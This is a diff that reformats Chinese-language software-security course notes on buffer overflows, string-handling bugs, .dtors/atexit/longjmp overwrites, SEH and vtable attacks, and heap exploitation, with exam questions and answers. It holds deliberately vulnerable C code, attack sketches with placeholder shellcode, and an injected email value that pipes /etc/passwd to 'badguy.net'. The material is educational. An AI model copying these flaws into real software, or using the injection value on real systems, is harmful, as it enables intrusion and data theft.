@@ -106,7 +106,12 @@ C++面向对象多态特性的重要机制。C++类的成员函数在声明时�
 **关键结构：**
 
 ~~~text
-Freelist[128]  // 数组|+-- Freelist[i] : LIST_ENTRY { flink, blink }   // 双向链表头| ＿＿＿＿ |v ＿＿＿＿ v(next free) (prev free)
+Freelist[128]  // 数组
+|
++-- Freelist[i] : LIST_ENTRY { flink, blink }   // 双向链表头
+                            | ＿＿＿＿ |
+                            v ＿＿＿＿ v
+                      (next free)    (prev free)
 ~~~
 
 空闲块用户区前8字节常保存链表指针：[ flink (4B) ][ blink (4B) ] ...
@@ -545,32 +550,33 @@ int funca()
 ## 1.3 修改邻接变量（实验部分，理解为主）
 
 ~~~c
-#include<stdio.h>
+#include <stdio.h>
 #define PASSWORD “1234567”
-int verify_password(char* password){
-int authenticated;
-char buffer[8];
-authenticated = strcmp(password,PASSWORD);
-~~~
 
-**比较函数**
+int verify_password(char* password) {
+    int authenticated;
+    char buffer[8];
+    authenticated = strcmp(password, PASSWORD); // 比较函数
+    strcpy(buffer, password); // 这里会发生溢出 // 字符串复制函数
+    return authenticated;
+}
 
-~~~c
-strcpy(buffer,password);//这里会发生溢出 //字符串复制函数
-return authenticated;}
-void main(){
-int valid_flag=0;
-char password[1024];
-while(1){
-printf(“please input password:”);
-scanf(“%s”,password);
-valid_flag = verify_password(password);
-if(valid_flag){
-printf(“incorrect password!\n”);}
-else{
-printf(“Congratulations!You have passed the verification!\n”);
-break;
-}}}
+void main() {
+    int valid_flag = 0;
+    char password[1024];
+    while (1) {
+        printf(“please input password:”);
+        scanf(“%s”, password);
+        valid_flag = verify_password(password);
+        if (valid_flag) {
+            printf(“incorrect password!\n”);
+        }
+        else {
+            printf(“Congratulations!You have passed the verification!\n”);
+            break;
+        }
+    }
+}
 ~~~
 
 ![[软件安全/images/原件21-015-图01.png|436]]
@@ -649,98 +655,114 @@ break;
 
 ~~~cpp
 int main(void) {
-char Password[80];
-puts("Enter 8 character password:");
-gets(Password);
-...}
+    char Password[80];
+    puts("Enter 8 character password:");
+    gets(Password);
+    ...
+}
 ~~~
 
 **〔练习〕** **1.2** 下面复制和连接字符串时也容易出现错误，因为标准strcpy()和strcat()函数执行的都是无边界复制操作。
 
 ~~~cpp
 int main(int argc, char *argv[]) {
-char name[2048];
-strcpy(name, argv[1]);
-strcat(name, " = ");
-strcat(name, argv[2]);
-//上面三个函数都会越界写
-...}
+    char name[2048];
+    strcpy(name, argv[1]);
+    strcat(name, " = ");
+    strcat(name, argv[2]);
+    // 上面三个函数都会越界写
+    ...
+}
 ~~~
 
 **1.3 简单的解决方案**：利用strlen()测试输入字符串的长度然后动态分配内存。
 
-**〔考试〕** 动态分配的代码题：
+**〔考试〕 动态分配的代码题：**
 
 ~~~cpp
 int main(int argc, char *argv[]) {
-char *buff = (char*)malloc(strlen(argv[1])+1); 
-// 确保为argv[1]中的命令行参数以及末尾空字符分配足够内存
-if (buff!= NULL) {
-strcpy(buff, argv[1]);
-printf("argv[1] = %s.\n", buff);}
-else {
-/* Couldn't get the memory - recover */}
-return 0;}
+    char *buff = (char*)malloc(strlen(argv[1])+1);
+    // 确保为argv[1]中的命令行参数以及末尾空字符分配足够内存
+    if (buff != NULL) {
+        strcpy(buff, argv[1]);
+        printf("argv[1] = %s.\n", buff);
+    }
+    else {
+        /* Couldn't get the memory - recover */
+    }
+    return 0;
+}
 ~~~
 
 **1.4 C++无界字符串复制**：对于下列的C++程序，如果用户输入多于11个字符，也会导致越界写。
 
 ~~~cpp
 #include <iostream.h>
+
 int main(void) {
-char buf[12];
-cin >> buf;
-cout << "echo: " << buf << endl;}
+    char buf[12];
+    cin >> buf;
+    cout << "echo: " << buf << endl;
+}
 ~~~
 
 **1.5 C++简单的解决方案**
 
 ~~~cpp
 #include <iostream.h>
+
 int main() {
-char buf[12];
-cin.width(12);
-/* 如果其域宽（继承自ios_base：：width）被设置为大于0，提取操作可以被限制为只提取指定数量的字符 */
-cin >> buf; // 一次提取操作调用结束后域宽被重置为0
-cout << "echo: " << buf << endl; }
+    char buf[12];
+    cin.width(12);
+    /* 如果其域宽（继承自ios_base：：width）被设置为大于0，提取操作可以被限制为只提取指定数量的字符 */
+    cin >> buf; // 一次提取操作调用结束后域宽被重置为0
+    cout << "echo: " << buf << endl; }
 ~~~
 
 ### 2. 差一错误
 
-**〔考试〕** 考试题：以下程序预期的打印结果有几种情况？3
+**〔考试〕考试题：以下程序预期的打印结果有几种情况？**
 
 ~~~cpp
 int main(int argc, char* argv[]) {
-char source[10];
-strcpy(source, "0123456789");
-char *dest = (char*)malloc(strlen(source));
-for (int i = 1; i <= 11; i++) {
-dest[i] = source[i];}
-dest[i] = '\0';
-printf("dest = %s", dest);}
+    char source[10];
+    strcpy(source, "0123456789");
+    char *dest = (char*)malloc(strlen(source));
+    for (int i = 1; i <= 11; i++) {
+        dest[i] = source[i];
+    }
+    dest[i] = '\0';
+    printf("dest = %s", dest);
+}
 ~~~
 
-**2.1** source字符数组（第2行声明）为10字节，但strcpy()（第3行）却对其复制了11个字节，包括一个结尾空字符串  
-**2.2** malloc()（第4行）在堆上分配长度等于source字符串长度的内存。然而，strlen()返回的长度值并没考虑结尾空字符  
-**2.3** for循环的索引值i（第5行）是从1开始的，但C中数组索引值是从0开始的  
-**2.4** for循环结束条件是i\<=11，可能比程序员期待的多迭代一次  
-**2.5 第7行的赋值操作会导致越界写**
+> [!answer]- 原文作答与说明
+> 3
+>
+> **2.1** source字符数组（第2行声明）为10字节，但strcpy()（第3行）却对其复制了11个字节，包括一个结尾空字符串  
+> **2.2** malloc()（第4行）在堆上分配长度等于source字符串长度的内存。然而，strlen()返回的长度值并没考虑结尾空字符  
+> **2.3** for循环的索引值i（第5行）是从1开始的，但C中数组索引值是从0开始的  
+> **2.4** for循环结束条件是i\<=11，可能比程序员期待的多迭代一次  
+> **2.5 第7行的赋值操作会导致越界写**
+
+> [!warning]- 原稿待核验
+> 原题问打印结果，题末仅附数字“3”，下文列出的是代码中的问题。该数字按原文保留，不能据此确定打印结果。
 
 ### 〔练习〕 3. 空结尾错误
 
 **3.1** 当使用C风格字符时，另一个常见的问题是字符串末尾没有正确的空字符。
 
-**〔练习〕** 练习题：给这段代码问你是什么错误
+**〔练习〕练习题：给这段代码问你是什么错误**
 
 ~~~cpp
 int main(int argc, char* argv[]) {
-char a[16];
-char b[16];
-char c[32];
-strncpy(a, "0123456789abcdef", sizeof(a));
-strncpy(b, "0123456789abcdef", sizeof(b)); 
-// a[]和b[]都没有正确地结尾
-strncpy(c, a, sizeof(c));
+    char a[16];
+    char b[16];
+    char c[32];
+    strncpy(a, "0123456789abcdef", sizeof(a));
+    strncpy(b, "0123456789abcdef", sizeof(b));
+    // a[]和b[]都没有正确地结尾
+    strncpy(c, a, sizeof(c));
 }
 ~~~
 
@@ -762,14 +784,16 @@ char *strncpy(char * restrict s1, const char * restrict s2, size_t n);
 
 ~~~cpp
 int main(int argc, char *argv[]) { //参数超过128，数组越界
-int i = 0;
-char buff[128];
-char *arg1 = argv[1];
-while (arg1[i] != '\0' ) {
-buff[i] = arg1[i];
-i++;}
-buff[i] = '\0';
-printf("buff = %s\n", buff);}
+    int i = 0;
+    char buff[128];
+    char *arg1 = argv[1];
+    while (arg1[i] != '\0' ) {
+        buff[i] = arg1[i];
+        i++;
+    }
+    buff[i] = '\0';
+    printf("buff = %s\n", buff);
+}
 ~~~
 
 由于C风格字符事实际上就是字符数组，因此完全有可能在不调用任何函数的情况下做了不安全的字符串操作。
@@ -779,14 +803,14 @@ printf("buff = %s\n", buff);}
 **6.1** 应用程序输入一个用户的email地址，并把地址写入缓冲区[Viega 03]
 
 ~~~c
-sprintf(buffer,"/bin/mail %s < /tmp/email",addr);
+sprintf(buffer, "/bin/mail %s < /tmp/email", addr);
 ~~~
 
 **6.2** 使用system()调用执行缓冲区中的数据。
 
 **6.3** 当用户输入下列格式的一个email地址的时候，就会出现风险：
 
-~~~c
+~~~text
 bogus@addr.com;cat/etc/passwd|mail 
 some@badguy.net
 ~~~
@@ -797,10 +821,7 @@ some@badguy.net
 
 ### 1. 程序栈
 
-**1.1 〔练习与考试〕** 栈通过存储下列内容来追踪程序的执行和状态：
-调用函数的返回地址、
-函数参数、
-局部（临时）变量
+**1.1 〔练习与考试〕** 栈通过存储下列内容来追踪程序的执行和状态：调用函数的返回地址、函数参数、局部（临时）变量
 
 **1.2 在下列情况下栈需要被修改**：在函数调用期间、函数初始化期间、从子例程返回时
 
@@ -827,37 +848,40 @@ some@badguy.net
 
 ![[软件安全/images/原件21-019-图03.png|501]]
 
-**2.4** 程序案例考试12分大题原题：根据输入的不同，列举并分析下图程序可能的结果？
+**2.4 程序案例**
+
+**考试12分大题原题：根据输入的不同，列举并分析下图程序可能的结果？**
 
 ~~~c
 bool IsPasswordOK(void) {
-char Password[12]; // Memory 存储pwd
-gets(Password); // Get input from keyboard
-if (!strcmp(Password,"goodpass")) return(true); 
-// Password Good
-else return(false); // Password Invalid
+    char Password[12]; // Memory 存储pwd
+    gets(Password); // Get input from keyboard
+    if (!strcmp(Password, "goodpass")) return(true);
+    // Password Good
+    else return(false); // Password Invalid
 }
+
 void main(void) {
-bool PwStatus; // Password Status
-puts("Enter Password:"); // Print
+    bool PwStatus; // Password Status
+    puts("Enter Password:"); // Print
+    PwStatus = IsPasswordOK(); // Get & Check Password
+    if (PwStatus == false) {
+        puts("Access denied"); // Print
+        exit(-1); // Terminate Program
+    }
+    else puts("Access granted"); // Print
+}
 ~~~
 
-~~~c
-PwStatus=IsPasswordOK(); // Get & Check Password
-if (PwStatus == false) {
-puts("Access denied"); // Print
-exit(-1); // Terminate Program}
-else puts("Access granted");// Print}
-~~~
-
-**答题：**
-
-1. 输入"goodpass"（正确密码）。结果显示"Access granted"。因为strcmp比较字符串相等返回0，!0=1，返回true。
-2. **输入其他错误密码（长度≤11字符）**："wrong"、"123456"、"hello123"。显示"Access denied"并退出。因为strcmp返回非0，!非0=0，返回false。
-3. **输入长度正好为11字符的字符串**："12345678901"（11字符），结果正常验证。因为Password[12]可存储11字符+\0，恰好不溢出。
-4. **输入长度≥12字符的字符串**："AAAAAAAAAAAA"（12个A）。由于长度：12字符+\0=13字节>数组大小12字节。
-
-Password[12]只能存储11个字符+1个'\0'，输入≥12字符会导致数组越界。结果缓冲区溢出。可能导致破坏栈上相邻内存、可能修改函数返回地址、程序可能崩溃（段错误）、可能被利用执行任意代码。
+> [!answer]- 原文作答
+> **答题：**
+>
+> 1. 输入"goodpass"（正确密码）。结果显示"Access granted"。因为strcmp比较字符串相等返回0，!0=1，返回true。
+> 2. **输入其他错误密码（长度≤11字符）**："wrong"、"123456"、"hello123"。显示"Access denied"并退出。因为strcmp返回非0，!非0=0，返回false。
+> 3. **输入长度正好为11字符的字符串**："12345678901"（11字符），结果正常验证。因为Password[12]可存储11字符+\0，恰好不溢出。
+> 4. **输入长度≥12字符的字符串**："AAAAAAAAAAAA"（12个A）。由于长度：12字符+\0=13字节>数组大小12字节。
+>
+> Password[12]只能存储11个字符+1个'\0'，输入≥12字符会导致数组越界。结果缓冲区溢出。可能导致破坏栈上相邻内存、可能修改函数返回地址、程序可能崩溃（段错误）、可能被利用执行任意代码。
 
 1. 执行IsPasswordOK()函数之前，栈中的信息
 
@@ -916,13 +940,17 @@ Password[12]只能存储11个字符+1个'\0'，输入≥12字符会导致数组�
 
 ~~~c
 #include <string.h>
-int get_buff(char *user_input){
-char buff[4];
-memcpy(buff, user_input, strlen(user_input)+1);
-return 0;}
-int main(int argc, char *argv[]){
-get_buff(argv[1]);
-return 0;}
+
+int get_buff(char *user_input) {
+    char buff[4];
+    memcpy(buff, user_input, strlen(user_input)+1);
+    return 0;
+}
+
+int main(int argc, char *argv[]) {
+    get_buff(argv[1]);
+    return 0;
+}
 ~~~
 
 利用：用存在的函数地址覆写返回地址；创建栈帧来链接函数调用；再现原始帧返回的程序，不进行检测并恢复执行
@@ -965,9 +993,11 @@ return 0;}
 
 ~~~cpp
 int myfunc(const char *arg) {
-char buff[100];
-if (strlen(arg) >= sizeof(buff)) {
-abort();}}
+    char buff[100];
+    if (strlen(arg) >= sizeof(buff)) {
+        abort();
+    }
+}
 ~~~
 
 **1.2 strlcpy()和strlcat()**
@@ -1071,18 +1101,19 @@ strlcat()函数把非空结尾的字符串src连接到dst末尾（不超过size�
 **3.2 BSS段包含了所有未初始化的全局变量**  
 **3.3** 已初始化的全局变量和未初始化变量分开是为了让汇编器不将未初始化的变量内容写入目标文件
 
-**〔练习〕** 要熟悉这段代码，练习题有，考某行代码存储空间在哪？
+**〔练习〕 要熟悉这段代码，练习题有，考某行代码存储空间在哪？**
 
 ~~~cpp
 static int GLOBAL_INIT = 1; /* data segment, global */
 static int global_uninit; /* BSS segment, global */
+
 void main(int argc, char **argv) { /* stack, local */
-int local_init = 1; /* stack, local */
-int local_uninit; /* stack, local */
-static int local_static_init = 1; /* data seg, local */
-static int local_static_uninit; /* BSS segment, local */
-/* storage for buff_ptr is stack, local */
-/* allocated memory is heap, local */
+    int local_init = 1; /* stack, local */
+    int local_uninit; /* stack, local */
+    static int local_static_init = 1; /* data seg, local */
+    static int local_static_uninit; /* BSS segment, local */
+    /* storage for buff_ptr is stack, local */
+    /* allocated memory is heap, local */
 }
 ~~~
 
@@ -1124,15 +1155,16 @@ int main(int argc, char **argv) {
 程序存在漏洞可被缓冲区溢出利用。缓冲区和函数指针都未初始化，因此存在于BSS段。
 
 ~~~c
-void good_function(const char *str) {...} 
+void good_function(const char *str) {...}
+
 void main(int argc, char **argv) {
-static char buff[BUFFSIZE]; // 静态字符数组buff
-static void (*funcPtr)(const char *str); 
-// 当程序执行到funcPtr标识的函数的时候，shellcode将会取代good_function()得以执行
-funcPtr = &good_function; // funcPtr都是未初始化的，并且存储于BSS段
-strncpy(buff, argv[1], strlen(argv[1])); 
-// 当argv[1]的长度大于BUFFSIZE的时候，就会发生缓冲区溢出
-(void)(*funcPtr)(argv[2]); 
+    static char buff[BUFFSIZE]; // 静态字符数组buff
+    static void (*funcPtr)(const char *str);
+    // 当程序执行到funcPtr标识的函数的时候，shellcode将会取代good_function()得以执行
+    funcPtr = &good_function; // funcPtr都是未初始化的，并且存储于BSS段
+    strncpy(buff, argv[1], strlen(argv[1]));
+    // 当argv[1]的长度大于BUFFSIZE的时候，就会发生缓冲区溢出
+    (void)(*funcPtr)(argv[2]);
 }
 ~~~
 
@@ -1142,21 +1174,24 @@ strncpy(buff, argv[1], strlen(argv[1]));
 
 ~~~c
 void foo(void * arg, size_t len) {
-char buff[100]; // 缓冲区容易被漏洞利用
-long val = …; 
-long *ptr = …;
-memcpy(buff, arg, len); 
-*ptr = val; 
-…
-return;
+    char buff[100]; // 缓冲区容易被漏洞利用
+    long val = …;
+    long *ptr = …;
+    memcpy(buff, arg, len);
+    *ptr = val;
+    …
+    return;
 }
 ~~~
 
-memcpy(buff, arg, len)：在溢出缓冲区后，攻击者可以覆写ptr和val
-
-\*ptr = val：会发生任意内存写任意内存写可以改变程序控制流。如果指针长度等于重要的数据结构长度，任意内存写会更容易。
-
-Intel 32 Architectures：sizeof(void*) = sizeof(int) = sizeof(long) = 4B
+> [!answer]- 原文参考答案
+> `memcpy(buff, arg, len)`：在溢出缓冲区后，攻击者可以覆写ptr和val
+>
+> `*ptr = val`：会发生任意内存写
+>
+> 任意内存写可以改变程序控制流。如果指针长度等于重要的数据结构长度，任意内存写会更容易。
+>
+> Intel 32 Architectures：`sizeof(void*) = sizeof(int) = sizeof(long) = 4B`
 
 ### 6. 修改指令指针
 
@@ -1206,7 +1241,6 @@ int _tmain(int argc, _TCHAR* argv[]) {
 | 间接调用 | `0042417F` | `FF 15 00 84 47 00` | 函数指针 `funcPtr` 的存储地址，需从该位置读取函数入口地址。 |
 | 直接调用 | `00424194` | `E8 E0 E2 FF FF`    | 被调用函数的入口地址相对于下一条指令地址的偏移量。           |
 
-
 **问题**：地址 `0x00478400` 中存储的值是什么？它表示什么？
 
 > [!answer]- 原文参考答案
@@ -1237,58 +1271,74 @@ int _tmain(int argc, _TCHAR* argv[]) {
 
 **9.1 .dtors区**
 
-gcc允许：keyword is __attribute__
+gcc允许：keyword is `__attribute__`
 
 ~~~cpp
 static void start(void) __attribute__ ((constructor));
 static void stop(void) __attribute__ ((destructor));
 ~~~
 
-constructor属性:函数在main()之前被调用
+`constructor` 属性: 函数在main()之前被调用
 
-destructor属性:函数将在main()执行完成后进行调用
+`destructor` 属性: 函数将在main()执行完成后进行调用
 
 构造函数和析构函数分别存储于生成的ELF可执行映像的.ctors和.dtors区中
 
 ~~~cpp
 static void create(void)
-__ttribute__ ((constructor));
+    __ttribute__ ((constructor));
 static void destroy (void)
-__attribute__ ((destructor));
+    __attribute__ ((destructor));
+
 int main(int argc, char *argv[]) {
-printf("create: %p.\n", create);
-printf("destroy: %p.\n", destroy);
-exit(EXIT_SUCCESS);}
+    printf("create: %p.\n", create);
+    printf("destroy: %p.\n", destroy);
+    exit(EXIT_SUCCESS);
+}
+
 void create(void) {
-printf("create called.\n");}
-/* create called. create: 0x80483a0. destroy: 0x80483b8. destroy called. */
+    printf("create called.\n");
+}
+
+/*
+    create called.
+    create: 0x80483a0.
+    destroy: 0x80483b8.
+    destroy called.
+*/
+
 void destroy(void) {
-printf("destroy called.\n");}
+    printf("destroy called.\n");
+}
 ~~~
 
-这两个区都有如下的布局形式：0xffffffff {function-address} 0x00000000
+这两个区都有如下的布局形式：`0xffffffff {function-address} 0x00000000`
 
 .ctors和.dtors区映射到进程地址空间后，默认属性为可写
 
-漏洞利用程序从未利用过构造函数，因为它们都在main()函数之前执行攻击者的兴趣集中在析构函数和.dtors区上可以使用objdump命令检查可执行映像中.dtors区中的内容攻击者可以通过覆写.dtors区中的函数指针的地址从而将程序控制权转移到任意的代码如果攻击者能够读取到目标二进制文件，那么通过分析ELF映像，很容易就能确定要覆写的确切位置。即使没有指定任何析构函数，.dtors区仍然存在。在这种情况下.dtors区中只含有头、尾标签而中间没有函数地址、仍然可以通过将尾标签0x00000000覆写未攻击者提供的外壳代码的地址，从而将控制转移过去。如果外壳代码返回，则进程将会继续调用接下来的函数直到遇到尾标签或发现错误为止。
+漏洞利用程序从未利用过构造函数，因为它们都在main()函数之前执行攻击者的兴趣集中在析构函数和.dtors区上可以使用objdump命令检查可执行映像中.dtors区中的内容攻击者可以通过覆写.dtors区中的函数指针的地址从而将程序控制权转移到任意的代码如果攻击者能够读取到目标二进制文件，那么通过分析ELF映像，很容易就能确定要覆写的确切位置。即使没有指定任何析构函数，.dtors区仍然存在。
+
+在这种情况下.dtors区中只含有头、尾标签而中间没有函数地址、仍然可以通过将尾标签0x00000000覆写未攻击者提供的外壳代码的地址，从而将控制转移过去。如果外壳代码返回，则进程将会继续调用接下来的函数直到遇到尾标签或发现错误为止。
 
 对于攻击者而言，覆写.dtors区的好处在于：该区总是存在并且会映射到内存中然而：.dtors仅存在于用GCC编译和链接的程序中。有时候很难找到合适的外壳代码注入点，使得在main()退出后外壳代码仍然能够驻留在内存中
 
 **9.2 atexit() on_exit()**
 
-atexit()：C99定义的通用工具函数。可以注册无参函数，并在程序正常结束后调用该函数。C99要求实现支持至少32个函数的注册。
+`atexit()`：C99定义的通用工具函数。可以注册无参函数，并在程序正常结束后调用该函数。C99要求实现支持至少32个函数的注册。
 
-on_exit()：在SunOS下相似功能。也存在libc4, libc5, glibc。
+`on_exit()`：在SunOS下相似功能。也存在libc4, libc5, glibc。
 
 ~~~cpp
 #include <stdio.h>
+
 char *glob;
 void test(void) {
-printf("%s", glob);
+    printf("%s", glob);
 }
+
 int main(void) {
-atexit(test);
-glob = "Exiting.\n";
+    atexit(test);
+    glob = "Exiting.\n";
 }
 ~~~
 
@@ -1318,16 +1368,27 @@ longjmp()示例：longjmp()返回控制权给调用set_jmp()的指针。
 
 ~~~cpp
 #include <setjmp.h>
+
 jmp_buf buf;
 void g(int n);
 void h(int n);
 int n = 6;
-void f(void){ setjmp(buf); g(n);}
-void g(int n){ h(n);}
-void h(int n) { longjmp(buf, 2);}
-int main (void){
-f();
-return 0;
+void f(void) {
+    setjmp(buf);
+    g(n);
+}
+
+void g(int n) {
+    h(n);
+}
+
+void h(int n) {
+    longjmp(buf, 2);
+}
+
+int main (void) {
+    f();
+    return 0;
 }
 ~~~
 
@@ -1343,18 +1404,23 @@ typedef int __jmp_buf[6];
 # define JB_PC 5
 # define JB_SIZE 24
 typedef struct __jmp_buf_tag {
-__jmp_buf __jmpbuf; 
-int __mask_was_saved; 
-__sigset_t __saved_mask; 
+    __jmp_buf __jmpbuf;
+    int __mask_was_saved;
+    __sigset_t __saved_mask;
 } jmp_buf[1]
-longjmp(env, i) 
-movl i, %eax /* return i */
-movl env.__jmpbuf[JB_BP], %ebp // movl指令恢复BP
 ~~~
 
+`longjmp(env, i)`
+
 ~~~asm
-movl env.__jmpbuf[JB_SP], %esp // movl指令恢复栈指针jmp (env.__jmpbuf[JB_PC]) // 将程序控制权转移到保存的PC
+movl   i, %eax /* return i */
+movl   env.__jmpbuf[JB_BP], %ebp // movl指令恢复BP
+movl   env.__jmpbuf[JB_SP], %esp // movl指令恢复栈指针
+jmp    (env.__jmpbuf[JB_PC]) // 将程序控制权转移到保存的PC
 ~~~
+
+> [!warning]- 原稿待核验
+> 原稿中 `jmp_buf[1]` 后未见分号。此处将类型声明、函数调用与汇编分开展示，未补写缺失的符号。
 
 **9.4 异常处理**
 
@@ -1370,13 +1436,13 @@ __finally是微软对C/C++语言的扩展，被调用来清理由try块说明的
 
 ~~~cpp
 try {
- // Do stuff here
+    // Do stuff here
 }
-catch(…){
- // Handle exception here
+catch (…) {
+    // Handle exception here
 }
 __finally {
- // Handle cleanup here
+    // Handle cleanup here
 }
 ~~~
 
@@ -1432,32 +1498,34 @@ Windows为进程提供了一个全局异常过滤器和处理程序，如果之�
 
 **虚函数攻击代码：**
 
-~~~c
-char[] shellcode="......";
+~~~cpp
+char[] shellcode = "......";
 class vf
 {
 public:
-char buf[200];
-virtual void test(void){
-cout<<"Class Vtable::test()"<<endl;}
+    char buf[200];
+    virtual void test(void) {
+        cout<<"Class Vtable::test()"<<endl;
+    }
 };
 vf overflow, *p;
 // 这段程序声明了一个类，具有buf和虚函数test，声明它的实例overflow和指针p。
+
 void main(void)
 {
-LoadLibrary("user32.dll");
-char * p_vtable;
-p_vtable = overflow.buf-4;//point to virtual table
-__asm int 3
-//reset fake virtual table to 0x0042E430
-//the address may need to adjusted via runtime debug
-p_vtable[0]=0x30;
-p_vtable[1]=0xE4;
-p_vtable[2]=0x42;
-p_vtable[3]=0x00;
-strcpy(overflow.buf,shellcode1);//set fake virtual function pointer
-p=&overflow;
-p->test();
+    LoadLibrary("user32.dll");
+    char * p_vtable;
+    p_vtable = overflow.buf-4; //point to virtual table
+    __asm int 3
+    // reset fake virtual table to 0x0042E430
+    // the address may need to adjusted via runtime debug
+    p_vtable[0] = 0x30;
+    p_vtable[1] = 0xE4;
+    p_vtable[2] = 0x42;
+    p_vtable[3] = 0x00;
+    strcpy(overflow.buf, shellcode1); //set fake virtual function pointer
+    p =&overflow;
+    p->test();
 }
 ~~~
 
@@ -1507,26 +1575,29 @@ p->test();
 
 ~~~c
 #include <windows.h>
-char shellcode[]="\x90\x90…";
-//由于我们要得到shellcode起始位置，SEH地址等信息，所以我们先用0x90来进行填充
-DWORD MyExceptionhandler(void){
-printf("got an exception,press Enter to kill process!\n");
-getchar();
-ExitProcess(1);
-}//这是我们自己编写的异常处理函数
-void test(char* input){
-char buf[200];
-int zero=0;
-_asm int 3 //int 3指令可以中断进程开始调试
-_try{
-strcpy(buf,input);//产生栈溢出。
-zero=4/zero;//除0产生异常
+
+char shellcode[] = "\x90\x90…";
+// 由于我们要得到shellcode起始位置，SEH地址等信息，所以我们先用0x90来进行填充
+DWORD MyExceptionhandler(void) {
+    printf("got an exception,press Enter to kill process!\n");
+    getchar();
+    ExitProcess(1);
+} //这是我们自己编写的异常处理函数
+void test(char* input) {
+    char buf[200];
+    int zero = 0;
+    _asm int 3 //int 3指令可以中断进程开始调试
+    _try{
+        strcpy(buf, input); //产生栈溢出。
+        zero = 4/zero; //除0产生异常
+    }
+    _except(MyExceptionhandler()) {}
 }
-_except(MyExceptionhandler()){}
+
+int main() {
+    test(shellcode);
+    return 0;
 }
-int main(){
-test(shellcode);
-return 0;}
 ~~~
 
 **4.1** 函数test中存在典型的栈溢出漏洞。  
@@ -1598,6 +1669,7 @@ delete pointer;
 Type* pointer = new Type[N];
 //...
 delete[] pointer;
+
 // new关键字的初始化
 int* pi = new int(1);
 float* pf = new float(2.0f);
@@ -1644,27 +1716,25 @@ char* pc = new char('c');
 
 **1.3** Solaris 2.0系统的tar程序包括了/etc/passwd文件的片段
 
-**〔练习与考试〕** 考试练习题（解答题，看看）：该段代码存在什么错误？如何修复？
-
-1. int \*y = malloc(n \* sizeof(int))：分配的内存包含随机值，y[i]没有被初始化为0。需要调用calloc()将内存清零。
-2. 没有检查内存分配是否成功，函数返回局部变量的指针。
+**〔练习与考试〕考试练习题（解答题，看看）：该段代码存在什么错误？如何修复？**
 
 ~~~cpp
 /* return y = Ax */
-int *matvec(int **A, int *x, int n) { 
-int *y = malloc(n * sizeof(int));
-int i, j;
-for (i = 0; i < n; i++)
-for (j = 0; j < n; j++)
-y[i] += A[i][j] * x[j];
-~~~
-
-~~~cpp
-// y[i]初始化为零, 对么?
-/* 第7行的赋值语句假定y[i]初始化为0，用memset()或通过调用calloc()初始化内存 */
-return y;
+int *matvec(int **A, int *x, int n) {
+    int *y = malloc(n * sizeof(int));
+    int i, j;
+    for (i = 0; i < n; i++)
+        for (j = 0; j < n; j++)
+            y[i] += A[i][j] * x[j];
+    // y[i]初始化为零, 对么?
+    /* 第7行的赋值语句假定y[i]初始化为0，用memset()或通过调用calloc()初始化内存 */
+    return y;
 }
 ~~~
+
+> [!answer]- 原文参考答案
+> 1. `int *y = malloc(n * sizeof(int))`：分配的内存包含随机值，y[i]没有被初始化为0。需要调用calloc()将内存清零。
+> 2. 没有检查内存分配是否成功，函数返回局部变量的指针。
 
 ### 2. 未检查返回值
 
@@ -1672,38 +1742,43 @@ return y;
 **2.2 内存分配函数报告调用者状态**：VirtualAlloc()返回NULL、(MFC)new表达式抛出CMemoryException\*、HeapAlloc()可能返回NULL或者产生结构化异常。应用程序应该：决定什么时候错误发生，以合适方式处理异常。  
 **2.3** 如果不能分配请求的空间，那么malloc()函数返回一个空指针。在不能分配内存时，有个一致的恢复计划是需要的。
 
-**2.4 PhkMalloc**：提供了一个X选项，在启用主选项的情况下，当分配失败时，内存分配器会向标准错误输出设备打印一段诊断信息并调用abort()，而不是返回错误状态值。该选项可以通过在源代码中加入如下代码从而在编译时启用：extern char\*malloc_options;malloc_options = "X"
+**2.4 PhkMalloc**：提供了一个X选项，在启用主选项的情况下，当分配失败时，内存分配器会向标准错误输出设备打印一段诊断信息并调用abort()，而不是返回错误状态值。该选项可以通过在源代码中加入如下代码从而在编译时启用：
+
+~~~c
+extern char *malloc_options;
+malloc_options = "X"
+~~~
 
 **〔练习〕** **2.5** 如果没有内存可分配的话，malloc返回空指针。C++中的new表达式抛出bad_alloc异常：使用new，将分配封装在try块中。
 
-检查malloc返回值
+**检查malloc返回值**
 
 ~~~cpp
 int *i_ptr;
 i_ptr = (int *)malloc(sizeof(int)*nelements_wanted);
 if (i_ptr != NULL) {
-i_ptr[i] = i;
+    i_ptr[i] = i;
 } else {
-/* Couldn't get the memory - recover */
+    /* Couldn't get the memory - recover */
 }
 ~~~
 
-new表达式异常处理
+**new表达式异常处理**
 
 ~~~cpp
 try {
- int *pn = new int;
- int *pi = new int(5); 
- double *pd = new double(55.9); 
- int *buf = new int[10]; 
- . . .
+    int *pn = new int;
+    int *pi = new int(5);
+    double *pd = new double(55.9);
+    int *buf = new int[10];
+    . . .
 }
 catch (bad_alloc) {
- // handle failure from new
+    // handle failure from new
 }
 ~~~
 
-不合语法！
+**不合语法！**
 
 ~~~cpp
 int *pn = new int;
@@ -1739,6 +1814,7 @@ else { … }
 x = malloc(n * sizeof(int));
 /* manipulate x */
 free(x);
+
 y = malloc(n * sizeof(int));
 /* manipulate y */
 free(x);
@@ -1812,16 +1888,17 @@ BK -> fd = FD;
 ~~~c
 #include <stdlib.h>
 #include <string.h>
+
 int main(int argc, char *argv[]) {
-char *first, *second, *third;
-first = malloc(666); // 内存分配块 1
-second = malloc(12); // 内存分配块 2
-third = malloc(12); // 内存分配块 3
-strcpy(first, argv[1]);
-free(first); 
-free(second); 
-free(third); 
-return(0); 
+    char *first, *second, *third;
+    first = malloc(666); // 内存分配块 1
+    second = malloc(12); // 内存分配块 2
+    third = malloc(12); // 内存分配块 3
+    strcpy(first, argv[1]);
+    free(first);
+    free(second);
+    free(third);
+    return(0);
 }
 ~~~
 
@@ -1864,35 +1941,38 @@ return(0);
 #include <stdlib.h>
 #include <string.h>
 #include <stdio.h>
+
 int main(int argc, char *argv[])
-{ if (argc !=3){
-~~~
-
-~~~c
-printf("Usage: prog_name arg1 \n");
-exit(-1);
-}
-char *first, *second, *third;
-char *fourth, *fifth, *sixth;
-first = malloc(strlen(argv[2]) + 1);
-second = malloc(1500);
-third = malloc(12);
-fourth = malloc(666);
-fifth = malloc(1508);
-sixth = malloc(12);
-strcpy(first, argv[2]);
-free(fifth); 
-strcpy(fourth, argv[1]); 
-free(second);
-return(0);
+{
+    if (argc != 3) {
+        printf("Usage: prog_name arg1 \n");
+        exit(-1);
+    }
+    char *first, *second, *third;
+    char *fourth, *fifth, *sixth;
+    first = malloc(strlen(argv[2]) + 1);
+    second = malloc(1500);
+    third = malloc(12);
+    fourth = malloc(666);
